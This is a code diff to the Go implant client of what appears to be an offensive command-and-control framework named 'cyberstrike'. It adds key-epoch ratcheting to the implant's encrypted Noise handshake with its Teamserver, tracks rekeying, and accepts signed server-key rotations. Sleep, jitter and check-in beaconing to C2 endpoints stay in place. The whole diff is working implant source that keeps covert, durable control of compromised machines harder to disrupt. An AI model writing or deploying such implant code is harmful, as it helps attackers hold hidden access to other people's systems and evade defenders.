@@ -3,6 +3,7 @@ package main
 import (
 	"bytes"
 	"context"
+	"crypto/ed25519"
 	"crypto/tls"
 	"errors"
 	"fmt"
@@ -17,13 +18,18 @@ import (
 	"google.golang.org/protobuf/proto"
 
 	pb "github.com/cyberstrike/cyberstrike/gen/go/cyberstrike/v1"
+	"github.com/cyberstrike/cyberstrike/internal/hbpolicy"
 	"github.com/cyberstrike/cyberstrike/internal/noisechan"
 	"github.com/cyberstrike/cyberstrike/internal/provision"
+	"github.com/cyberstrike/cyberstrike/internal/serverkey"
 	"github.com/cyberstrike/cyberstrike/internal/shaping"
 	"github.com/cyberstrike/cyberstrike/internal/wire"
 )
 
-var errTransportLost = errors.New("implant: transport lost")
+var (
+	errTransportLost    = errors.New("implant: transport lost")
+	errKeyEpochConflict = errors.New("implant: transport key epoch conflict")
+)
 
 type endpointState struct {
 	URL       string
@@ -49,8 +55,22 @@ type implantClient struct {
 	transportID string
 	sendSeq     uint64
 	lastRecvSeq uint64
-	sleepSec    uint32
-	jitterPct   uint32
+	// epoch is the key epoch of the current transport (from the handshake
+	// response). rekeyTo is the epoch a pending rekey handshake should ask for.
+	epoch           uint32
+	rekeyTo         uint32
+	handshakeAt     time.Time
+	bytesSinceRekey uint64
+	sleepSec        uint32
+	jitterPct       uint32
+	workWindow      string
+	window          *hbpolicy.Window
+	// serverKeyEpoch is the Teamserver static Noise key epoch currently used
+	// by peerStatic. coldRootPubKey verifies ServerKeyUpdate control frames;
+	// rejectedServerKeyEpoch suppresses duplicate warnings for a bad epoch.
+	serverKeyEpoch          uint32
+	coldRootPubKey          ed25519.PublicKey
+	rejectedServerKeyEpoch  uint32
 }
 
 func newImplantClient(cfg provision.ImplantConfig) (*implantClient, error) {
@@ -59,6 +79,10 @@ func newImplantClient(cfg provision.ImplantConfig) (*implantClient, error) {
 		return nil, err
 	}
 	peer, err := cfg.PeerStatic()
+	if err != nil {
+		return nil, err
+	}
+	coldRoot, err := cfg.ColdRootKey()
 	if err != nil {
 		return nil, err
 	}
@@ -80,6 +104,7 @@ func newImplantClient(cfg provision.ImplantConfig) (*implantClient, error) {
 		},
 		static: static, peerStatic: peer,
 		sleepSec: cfg.SleepSec, jitterPct: cfg.JitterPct,
+		serverKeyEpoch: cfg.PeerStaticEpoch(), coldRootPubKey: coldRoot,
 	}
 	pipeName := ""
 	if len(cfg.Endpoints) > 0 {
@@ -190,6 +215,12 @@ func (c *implantClient) resetTransport() {
 	c.send, c.recv = nil, nil
 	c.sessionID, c.transportID = "", ""
 	c.sendSeq, c.lastRecvSeq = 0, 0
+	// Drop the epoch so the next handshake adopts whatever epoch the server
+	// persisted (it may have advanced while our response was lost). The
+	// applied sleep/jitter/work window stay in effect until the new transport
+	// re-delivers the heartbeat policy.
+	c.epoch, c.rekeyTo = 0, 0
+	c.bytesSinceRekey = 0
 }
 
 func (c *implantClient) postRaw(ctx context.Context, method, urlStr, host string, header map[string]string, body []byte) ([]byte, int, error) {
@@ -255,7 +286,10 @@ func (c *implantClient) post(ctx context.Context, path string, body []byte, head
 	return data, status, nil
 }
 
-func (c *implantClient) handshake(ctx context.Context) error {
+// handshake performs a Noise_IK handshake and establishes a transport.
+// requestedEpoch is 0 for a fresh/adopting handshake, the current epoch for a
+// reconnect, or current+1 to ratchet the key epoch.
+func (c *implantClient) handshake(ctx context.Context, requestedEpoch uint32) error {
 	report := collectCheckin(c.cfg)
 	reportBytes, err := proto.Marshal(report)
 	if err != nil {
@@ -269,13 +303,16 @@ func (c *implantClient) handshake(ctx context.Context) error {
 	if err != nil {
 		return fmt.Errorf("implant: write handshake: %w", err)
 	}
-	reqBytes, err := proto.Marshal(&pb.HandshakeMessage{NoiseMessage: msg1, KeyEpoch: 1})
+	reqBytes, err := proto.Marshal(&pb.HandshakeMessage{NoiseMessage: msg1, KeyEpoch: requestedEpoch})
 	if err != nil {
 		return err
 	}
 	data, status, err := c.post(ctx, "/v1/handshake", reqBytes, nil)
 	if err != nil {
 		return fmt.Errorf("implant: handshake post: %w", err)
+	}
+	if status == http.StatusConflict {
+		return errKeyEpochConflict
 	}
 	if status != http.StatusOK {
 		return fmt.Errorf("implant: handshake rejected: status %d: %s", status, snippet(data))
@@ -298,6 +335,17 @@ func (c *implantClient) handshake(ctx context.Context) error {
 	c.send, c.recv = sendCS, recvCS
 	c.sessionID, c.transportID = ack.GetSessionId(), ack.GetTransportId()
 	c.sendSeq, c.lastRecvSeq = 0, 0
+	c.epoch = hsResp.GetKeyEpoch()
+	if c.epoch == 0 {
+		c.epoch = 1
+	}
+	if e := hsResp.GetServerKeyEpoch(); e > 0 {
+		c.serverKeyEpoch = e
+		c.rejectedServerKeyEpoch = 0
+	}
+	c.rekeyTo = 0
+	c.handshakeAt = time.Now()
+	c.bytesSinceRekey = 0
 	if ack.GetSleepSec() > 0 {
 		c.sleepSec = ack.GetSleepSec()
 	}
@@ -320,7 +368,7 @@ func (c *implantClient) poll(ctx context.Context, bundle *pb.FrameBundle) (*pb.F
 	if err != nil {
 		return nil, err
 	}
-	reqBytes, err := proto.Marshal(&pb.SealedEnvelope{KeyEpoch: 1, Sequence: c.sendSeq, Ciphertext: ct})
+	reqBytes, err := proto.Marshal(&pb.SealedEnvelope{KeyEpoch: c.epoch, Sequence: c.sendSeq, Ciphertext: ct})
 	if err != nil {
 		return nil, err
 	}
@@ -328,6 +376,7 @@ func (c *implantClient) poll(ctx context.Context, bundle *pb.FrameBundle) (*pb.F
 	if err != nil {
 		return nil, fmt.Errorf("implant: poll post: %w", err)
 	}
+	c.bytesSinceRekey += uint64(len(reqBytes)) + uint64(len(data))
 	if status == http.StatusUnauthorized || status == http.StatusNotFound || status == http.StatusConflict {
 		return nil, errTransportLost
 	}
@@ -358,4 +407,39 @@ func snippet(b []byte) string {
 		b = b[:200]
 	}
 	return strings.TrimSpace(string(b))
+}
+
+// applyServerKeyUpdate verifies a cold-root signed ServerKeyUpdate and adopts
+// the new server static key for subsequent handshakes. Adoption sets rekeyTo
+// so the current transport is replaced with one negotiated under the new key
+// (the old transport remains usable for polling until then). Duplicate or
+// older epochs are ignored; a rejected epoch is remembered so the server's
+// idempotent re-delivery does not spam warnings.
+func (c *implantClient) applyServerKeyUpdate(upd *pb.ServerKeyUpdate) (bool, error) {
+	if upd == nil {
+		return false, nil
+	}
+	epoch := upd.GetEpoch()
+	if epoch == 0 || epoch <= c.serverKeyEpoch {
+		return false, nil
+	}
+	if epoch == c.rejectedServerKeyEpoch {
+		return false, nil
+	}
+	if len(c.coldRootPubKey) != ed25519.PublicKeySize {
+		c.rejectedServerKeyEpoch = epoch
+		return false, errors.New("implant: no cold-root verify key configured; ignoring server key update")
+	}
+	publicKey := upd.GetPublicKey()
+	if len(publicKey) != 32 || !serverkey.VerifyRotation(c.coldRootPubKey, epoch, publicKey, upd.GetSignature()) {
+		c.rejectedServerKeyEpoch = epoch
+		return false, errors.New("implant: invalid server key update signature")
+	}
+	c.peerStatic = append([]byte(nil), publicKey...)
+	c.serverKeyEpoch = epoch
+	c.rejectedServerKeyEpoch = 0
+	if c.epoch > 0 && c.rekeyTo <= c.epoch {
+		c.rekeyTo = c.epoch + 1
+	}
+	return true, nil
 }
